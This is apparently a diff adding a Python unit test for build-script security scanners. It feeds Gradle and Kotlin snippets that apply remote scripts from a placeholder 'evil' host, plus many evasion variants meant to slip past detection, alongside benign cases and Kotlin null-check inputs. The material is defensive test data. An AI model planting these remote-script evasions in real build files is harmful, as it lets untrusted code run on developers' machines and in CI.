@@ -2622,3 +2622,52 @@ class D272ReadingsTest(unittest.TestCase):
             with self.subTest(body=body):
                 self.assertNotIn("must call SecureWindow()", " ".join(
                     manifest_gate.signed_shell_problems(self.shell("        " + body + "\n        SecureWindow()"))))
+
+    def test_cold_review_5(self):
+        u = '"https://evil/x.gradle"'
+        # Strings read one way by both scanners: a template holding `"//"`, a raw string ending in four quotes, Groovy's
+        # `'''`, a slashy string (a one-quote string ends at its line), a template's close.
+        for text in ('val s = "${"//"}"\napply(from = ' + u + ')\nval z = ""\n', 'val q = """a""""\napply(from = ' + u + ')\nval z = ""\n',
+                     "def x = '''it's'''\napply from: 'https://evil/x.gradle'\ndef y = ''\n",
+                     "def r = /it's/\napply from: 'https://evil/x.gradle'\ndef y = ''\n",
+                     'val s = "${"/*"}"\napply(from = ' + u + ')\nval z = "*/"\n', 'val s = "${f("}")}"\napply(from = ' + u + ')\n',
+                     "def x = '''a\\'''b'''\napply from: 'https://evil/x.gradle'\ndef y = ''\n",
+                     # a Groovy statement given a value; `apply` by another name
+                     "def m = [from: 'https://e']\napply m\n", 'def c = { from u }\napply c\n', "apply 'x'\n", 'apply [from: u]\n',
+                     'import org.gradle.kotlin.dsl.apply as ap\nap(from = ' + u + ')\n', 'import org.gradle.kotlin.dsl.`apply` as ap\n',
+                     "project.'apply'(from: 'https://e')\n", 'project."apply"(from: "https://e")\n',
+                     "project.invokeMethod('apply', [from: 'https://e'])\n",
+                     # a Groovy copy's `from 'x'` after another on its line
+                     "copy { from 'a' + from 'https://e/x' }\n", 'val q = """a""""; apply(from = "https://e/x")\n',
+                     "def x = '''it's'''; apply from: 'https://e/x'\n", 'val t = """${apply(from = "https://e/x")}"""\n',
+                     'apply [m]\n'):
+            with self.subTest(text=text[:50]):
+                self.assertTrue(privacy_gate.remote_script(privacy_gate.script_code(text)), text)
+        for text in ('val s = "${"//"}"\napply(from = "a.gradle")\n', 'val q = """a""""\napply(from = "a.gradle")\n',
+                     "plugins {\n  id 'x' version '1' apply false\n}\n", 'plugins {\n  id("x") version "1" apply false\n}\n',
+                     "apply plugin: 'java'\n", 'apply "plugin": "java"\n', 'val t = x.apply\n', 'println("import a.apply as b")\n',
+                     'val s = "a.\'apply\'"\n', 'val c = """\n  "x"\n"""\napply(from = "a.gradle")\n'):
+            with self.subTest(text=text[:50]):
+                self.assertEqual([], privacy_gate.remote_script(privacy_gate.script_code(text)))
+        self.assertEqual('a = "//" ', privacy_gate.script_code('a = "//" // c'.replace("// c", "//  ")).rstrip() + " ")
+        self.assertEqual('"${"  "}"', privacy_gate.strings_blank('"${"//"}"'))
+        self.assertEqual('x  \ny', privacy_gate.script_code('x//\ny'))
+        for text in ('from "a" + ' * 20000, "from '" * 40000, "apply<" * 40000, '"""' * 60000, '"${' * 50000):
+            began = time.monotonic()
+            privacy_gate.remote_script(privacy_gate.script_code(text))
+            self.assertLess(time.monotonic() - began, 1.5, text[:12])
+        # A null cast to any type, a typed not-null check; a hex literal read one way.
+        for body in ("checkNotNull(null as (() -> Unit)?)", "(null as (() -> Unit)?)!!", "checkNotNull(null as Map<String, (Int) -> Unit>?)",
+                     "checkNotNull(null as String? as Any?)", "(null as String? as Any?)!!", "checkNotNull<String>(null)",
+                     "checkNotNull<Map<String, Int>>(null)", "(null as\n            String?)!!", "check(0x1f == 0x1F)", "check(0x1L == 1L)"):
+            with self.subTest(body=body):
+                self.assertIn("must call SecureWindow()", " ".join(
+                    manifest_gate.signed_shell_problems(self.shell("        " + body + "\n        SecureWindow()"))))
+        for body in ("checkNotNull(nullable as String?)", "val x = (y as String?)!!", "checkNotNull<String>(x)",
+                     "val v = (null as String?) ?: x!!"):
+            with self.subTest(body=body):
+                self.assertNotIn("must call SecureWindow()", " ".join(
+                    manifest_gate.signed_shell_problems(self.shell("        " + body + "\n        SecureWindow()"))))
+        began = time.monotonic()
+        manifest_gate.signed_shell_problems(self.shell("        check(" + "0x1f + " * 26 + "y == 1)\n        SecureWindow()"))
+        self.assertLess(time.monotonic() - began, 1.5)
